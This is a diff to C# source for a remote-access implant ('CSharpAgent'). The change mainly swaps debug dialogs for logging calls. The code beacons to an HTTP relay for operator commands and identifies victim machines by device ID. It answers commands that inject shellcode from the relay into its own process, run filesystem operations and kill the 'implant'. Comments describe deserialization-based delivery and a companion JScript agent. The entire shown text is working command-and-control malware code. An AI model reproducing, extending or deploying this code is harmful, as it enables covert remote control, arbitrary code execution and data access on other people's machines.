@@ -6,18 +6,18 @@ using System.Text;
 
 namespace CSharpAgent
 {
-    // The HTTP beacon loop — the SAME wire contract the JScript agent speaks (see the
+    // The HTTP beacon loop - the SAME wire contract the JScript agent speaks (see the
     // jscript-agent repo's "Beacon contract (v3)", spoken against the HTTP relay's root):
     //
     //   • synchronous POST to H_URL carrying the identity header set (X-Device-Id et al.) on EVERY request
     //     (binary bodies; the JScript agent bridges raw bytes via ADODB.Stream);
-    //   • request body = a stream of [u32le length][bytes] frames — every reply owed
+    //   • request body = a stream of [u32le length][bytes] frames - every reply owed
     //     since the last POST, empty when none;
     //   • every successful answer is 200 whose body is the same frame stream of the
-    //     queued [opcode][payload] commands (batched up to 32 frames / 4 MiB) — an
+    //     queued [opcode][payload] commands (batched up to 32 frames / 4 MiB) - an
     //     empty body means nothing is queued, re-POST immediately (the relay's 20–30 s
     //     long-poll hold is the only sleep);
-    //   • any non-200 answer or transport failure is FATAL — Run() returns and the
+    //   • any non-200 answer or transport failure is FATAL - Run() returns and the
     //     deserialization below us unwinds. No retry loop: presence is re-established by
     //     re-delivery, not by burning CPU against a dead relay.
     internal static class Beacon
@@ -25,31 +25,29 @@ namespace CSharpAgent
         
         internal static void Run(string beaconUrl)
         {
-#if DEBUG
-            Diag.Show("[3] Run", "Beacon.Run entered — adding Tls12 onto the OS-default TLS mask (|=, never replace)");
-#endif
-            // ADD Tls12 to the OS-default protocol mask — never REPLACE it. The Tls12-only
+            Logger.Info("[3] Beacon.Run entered - adding Tls12 onto the OS-default TLS mask (|=, never replace)");
+            // ADD Tls12 to the OS-default protocol mask - never REPLACE it. The Tls12-only
             // assignment bricked stock Win7: its schannel predates TLS 1.2 (unless KB 3140245
             // is installed), so the HTTPS beacon died before the first POST and the 0x0B
             // handover reported a FALSE success. With |= Win10/11 still negotiate 1.2 while
-            // Win7 keeps its legacy protocols — the relay edge accepts TLS 1.0 (the JScript
+            // Win7 keeps its legacy protocols - the relay edge accepts TLS 1.0 (the JScript
             // agent's own beacons ride it). The int-cast form works on CLR 2.0 where
             // SecurityProtocolType.Tls12 doesn't exist; stacks that reject the value
-            // throw — swallowed.
+            // throw - swallowed.
             try
             {
                 ServicePointManager.SecurityProtocol |= (SecurityProtocolType)3072;
             }
             catch { }
 #if DEBUG
-            // [4] — the mask AS THE RUNTIME SEES IT: 48=Ssl3, 192=Tls1.0, 768=Tls11,
+            // [4] - the mask AS THE RUNTIME SEES IT: 48=Ssl3, 192=Tls1.0, 768=Tls11,
             // 3072=Tls12. Stock Win7 + CLR2 reads 3312 (240|3072) after the |=; a value of
             // exactly 3072 here means the |= landed on a SystemDefault-0 stack and REPLACED
-            // the OS defaults — the Tls12-only brick again.
+            // the OS defaults - the Tls12-only brick again.
             try
             {
-                Diag.Show("[4] tls mask", "ServicePointManager.SecurityProtocol = " +
-                    ((int)ServicePointManager.SecurityProtocol));
+                Logger.Info("[4] tls mask - ServicePointManager.SecurityProtocol = {0}",
+                    (int)ServicePointManager.SecurityProtocol);
             }
             catch { }
 #endif
@@ -64,45 +62,41 @@ namespace CSharpAgent
                 if (headers[i][0] == "X-Device-Id") uuid = headers[i][1];
             Log("beaconing to " + beaconUrl + " as " + (uuid != "" ? uuid : "an unidentified machine"));
 #if DEBUG
-            // [5] — if [3] logged and this never does, Identity.Build threw (WMI/registry
+            // [5] - if [3] logged and this never does, Identity.Build threw (WMI/registry
             // access on the box) and the TypeInitializationException killed the process.
             // The OMITTED:… note names the header whose raw value carried wire-unsafe
-            // bytes — the ArgumentException that used to kill POST #1 before any I/O.
-            Diag.Show("[5] identity", "headers built — beaconing as " +
+            // bytes - the ArgumentException that used to kill POST #1 before any I/O.
+            Diag.Show("[5] identity", "headers built - beaconing as " +
                 (uuid != "" ? uuid : "AN UNIDENTIFIED MACHINE (empty X-Device-Id)") +
                 (Identity.LastCleaningNote != "" ? " | " + Identity.LastCleaningNote : ""));
 #endif
 
-            // OWED REPLY — the upgrade handover. We were deserialized by a 0x0B Upgrade command
+            // OWED REPLY - the upgrade handover. We were deserialized by a 0x0B Upgrade command
             // that the relay already delivered to the JScript agent on this machine; the
             // requester waiting on the relay's FIFO expects that command's status on the
             // NEXT request body this session sends. That next request is OUR first POST, so it
-            // carries status 0 + corrId 0 (chain completed; id 0 = unmatched — the command went
+            // carries status 0 + corrId 0 (chain completed; id 0 = unmatched - the command went
             // to the JScript agent, not us). Harmless when we were NOT started by an upgrade
             // (the relay drops an unsolicited response body with an empty awaiting FIFO).
-            var pending = new List<byte[]> { Reply(0, 0) }; // [status:u32][corrId:u32] — the owed reply
+            var pending = new List<byte[]> { Reply(0, 0) }; // [status:u32][corrId:u32] - the owed reply
             var post = 0;
 
             while (true)
             {
                 post++;
-#if DEBUG
-                // [6] only on the FIRST POST — healthy idle iterations stay silent (a line
+                // [6] only on the FIRST POST - healthy idle iterations stay silent (a line
                 // per 20-30 s long-poll would grow the file forever).
                 if (post == 1)
-                    Diag.Show("[6] POST #1", "sending " + BuildFrames(pending).Length +
-                        " bytes — the owed first beacon rides this one");
-#endif
+                    Logger.Info("[6] POST #1 - sending {0} bytes, the owed first beacon rides this one", BuildFrames(pending).Length);
+
                 byte[] responseBody;
 #if DEBUG
                 try { responseBody = Post(beaconUrl, headers, BuildFrames(pending)); }
                 catch (Exception ex)
                 {
-                    Diag.Show("[exit] POST #" + post + " threw",
-                        Diag.Describe(ex) +
-                        " | no inner chain, died before any bytes hit the wire = request SETUP (a header value — see [5]); " +
-                        "SecureChannelFailure = the TLS mask/schannel brick");
-                    Log("beacon failed — stopping");
+                    Logger.Error("[exit] POST #{0} threw - {1} | no inner chain, died before any bytes hit the wire = request SETUP (a header value - see [5]); " +
+                        "SecureChannelFailure = the TLS mask/schannel brick", post, Diag.Describe(ex));
+                    Log("beacon failed - stopping");
                     return;
                 }
 #else
@@ -111,35 +105,29 @@ namespace CSharpAgent
 #endif
                 if (responseBody == null)
                 {
-#if DEBUG
-                    Diag.Show("[exit] POST #" + post + " not 200",
-                        "answer was not a clean 200 — fatal per the beacon contract (no retry loop)");
-#endif
-                    Log("beacon failed — stopping");
+                    Logger.Error("[exit] POST #{0} not 200 - answer was not a clean 200, fatal per the beacon contract (no retry loop)", post);
+                    Logger.Error("[exit] beacon failed - stopping");
                     return;
                 }
-#if DEBUG
                 if (post == 1)
-                    Diag.Show("[7] POST #1 ok", "got " + responseBody.Length + " bytes back — transport established" +
-                        (responseBody.Length == 0 ? "; empty body = nothing queued, entering the silent beacon loop" : ""));
-#endif
+                    Logger.Info("[7] POST #1 ok - got {0} bytes back, transport established" +
+                        (responseBody.Length == 0 ? "; empty body = nothing queued, entering the silent beacon loop" : ""), responseBody.Length);
+
 
                 pending.Clear();
                 var frames = ParseFrames(responseBody);
                 if (frames == null)
                 {
-#if DEBUG
-                    Diag.Show("[exit] malformed", "response body is not a valid [u32le len][bytes] frame stream — fatal");
-#endif
-                    return; // malformed body — fatal, same as a bad status
+                    Logger.Error("[exit] malformed - response body is not a valid [u32le len][bytes] frame stream, fatal");
+                    return; // malformed body - fatal, same as a bad status
                 }
                 if (frames.Count == 0) continue;
                 foreach (var command in frames)
                 {
 #if DEBUG
-                    Diag.Show("[cmd] 0x" + (command.Length > 0 ? command[0].ToString("X2") : "00"),
-                        "command frame — " + command.Length + " bytes, corrId " +
-                        (command.Length >= 5 ? BitConverter.ToUInt32(command, 1).ToString() : "0"));
+                    Logger.Info("[cmd] 0x{0:X2} - command frame, {1} bytes, corrId {2}",
+                        command.Length > 0 ? command[0] : (byte)0, command.Length,
+                        command.Length >= 5 ? BitConverter.ToUInt32(command, 1) : 0);
 #endif
                     var reply = Dispatch(command);
                     if (reply != null) pending.Add(reply); // Exit never returns from Dispatch
@@ -152,15 +140,15 @@ namespace CSharpAgent
         // Same fire-and-forget contract the JScript agent speaks: POST with the full
         // identity header set plus X-Log-Only: 1, body = one frame holding the UTF-8
         // line. The relay answers an EMPTY 200 IMMEDIATELY (no long-poll hold) and
-        // broadcasts an agent_log event to the operator's events feed. NEVER fatal — a
-        // failed ship is swallowed — and there is no local echo at all (headless host).
+        // broadcasts an agent_log event to the operator's events feed. NEVER fatal - a
+        // failed ship is swallowed - and there is no local echo at all (headless host).
 
         private static string _beaconUrl;
         private static string[][] _headers;
 
         internal static void Log(string line)
         {
-            if (_beaconUrl == null || _headers == null) return; // not beaconing yet — nothing to ship on
+            if (_beaconUrl == null || _headers == null) return; // not beaconing yet - nothing to ship on
             try
             {
                 var bytes = Encoding.UTF8.GetBytes(line);
@@ -171,7 +159,7 @@ namespace CSharpAgent
                 var request = (HttpWebRequest)WebRequest.Create(_beaconUrl);
                 request.Method = "POST";
                 request.ContentType = "application/octet-stream";
-                // The relay answers immediately (no long-poll) — a short ceiling keeps a
+                // The relay answers immediately (no long-poll) - a short ceiling keeps a
                 // wedged relay from stalling the beacon loop for a full minute per line.
                 request.Timeout = 15000;
                 request.ReadWriteTimeout = 15000;
@@ -187,12 +175,12 @@ namespace CSharpAgent
             catch { }
         }
 
-        // Command dispatch. Commands arrive as [opcode][corrId:u32le][payload...] — the id is
+        // Command dispatch. Commands arrive as [opcode][corrId:u32le][payload...] - the id is
         // echoed in every reply after the status: [status:u32][corrId:u32] (id 0 = unmatched).
-        // Exit (0x0A) never returns — it kills the host process (and any
+        // Exit (0x0A) never returns - it kills the host process (and any
         // agent injected into it: correct "terminate implant" semantics). UpgradeNative (0x0C)
-        // is this breed's ONE capability; everything else — the deserialization UpgradeNetFramework
-        // included — replies status 2 (unknown for this breed), mirroring how the JScript
+        // is this breed's ONE capability; everything else - the deserialization UpgradeNetFramework
+        // included - replies status 2 (unknown for this breed), mirroring how the JScript
         // agent treats every command but its own.
         private static byte[] Dispatch(byte[] command)
         {
@@ -200,17 +188,15 @@ namespace CSharpAgent
             if (command.Length == 0) return Reply(2, 0);
             if (command[0] == 10)
             {
-#if DEBUG
-                Diag.Show("[exit] cmd 0x0A", "operator Exit — Environment.Exit(0) kills this process now");
-#endif
+                Logger.Error("[exit] cmd 0x0A - operator Exit, Environment.Exit(0) kills this process now");
                 Environment.Exit(0);
-                return null; // unreachable — Exit never returns
+                return null; // unreachable - Exit never returns
             }
             if (command[0] == 12)
             {
                 // Payload after the corrId: [binLen:u32le][PIC binary][ASCII `NAME=value` env
                 // lines] (the same env-line style the 0x0B headers use). The PIC bytes RIDE THE
-                // COMMAND — the C2 fetched them browser-side and embedded them, so there is no
+                // COMMAND - the C2 fetched them browser-side and embedded them, so there is no
                 // runtime download and no A_URL anywhere; W_URL (the relay the injected
                 // WebSocket agent reads from the process env) is the only current env var. We
                 // stay resident afterwards: the injected agent runs in THIS process, so
@@ -220,9 +206,7 @@ namespace CSharpAgent
                     var binLen = command.Length >= 9 ? BitConverter.ToInt32(command, 5) : 0;
                     if (binLen <= 0 || binLen > command.Length - 9)
                     {
-#if DEBUG
-                        Diag.Show("[exit] 0x0C", "bad or missing payload length — replying status 1 (nothing to inject)");
-#endif
+                        Logger.Error("[exit] 0x0C - bad or missing payload length, replying status 1 (nothing to inject)");
                         return Reply(1, corrId); // no/short payload ⇒ nothing to inject
                     }
                     var payload = new byte[binLen];
@@ -240,19 +224,17 @@ namespace CSharpAgent
                         if (nl < 0) break;
                         start = nl + 1;
                     }
-#if DEBUG
-                    Diag.Show("[0x0C] inject", "payload " + payload.Length + " bytes taken from the command — calling ShellcodeRunner.RunPayload");
-#endif
+
+                    Logger.Info("[0x0C] inject - payload {0} bytes taken from the command, calling ShellcodeRunner.RunPayload", payload.Length);
                     ShellcodeRunner.RunPayload(payload);
-#if DEBUG
-                    Diag.Show("[0x0C] done", "PIC agent injected into this process — staying resident, replying status 0");
-#endif
+
+                    Logger.Info("[0x0C] done - PIC agent injected into this process, staying resident, replying status 0");
                     return Reply(0, corrId);
                 }
 #if DEBUG
                 catch (Exception ex)
                 {
-                    Diag.Show("[exit] 0x0C failed", Diag.Describe(ex));
+                    Logger.Error("[exit] 0x0C failed {0}", Diag.Describe(ex));
                     return Reply(1, corrId);
                 }
 #else
@@ -288,25 +270,18 @@ namespace CSharpAgent
                                 BitConverter.ToUInt64(command, 5 + 8),
                                 BitConverter.ToUInt64(command, 5));  
                     }
-#if DEBUG
                     if (body == null)
-                        Diag.Show("[fs] 0x0" + command[0],
-                            "filesystem operation failed — replying status 1 (path/open/read/encode failure; see Fs.cs)");
-#endif
+                        Logger.Error("[fs] 0x0{0} filesystem operation failed - replying status 1 (path/open/read/encode failure; see Fs.cs)", command[0]);
                     return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
                 }
-#if DEBUG
+
                 catch (Exception ex)
                 {
-                    Diag.Show("[exit] fs 0x0" + command[0] + " threw", Diag.Describe(ex));
-                    return Reply(1, corrId);
-                }
-#else
-                catch (Exception)
-                {
-                    return Reply(1, corrId);
-                }
+#if DEBUG
+                    Logger.Error("[exit] fs 0x0{0} threw {1}", command[0], Diag.Describe(ex));
 #endif
+                    return Reply(1, corrId);
+                }
             }
             return Reply(2, corrId);
         }
@@ -360,7 +335,7 @@ namespace CSharpAgent
             }
         }
 
-        // --- Binary framing ([u32le length][bytes] per frame — see the contract header) ---
+        // --- Binary framing ([u32le length][bytes] per frame - see the contract header) ---
 
         private static byte[] BuildFrames(List<byte[]> frames)
         {
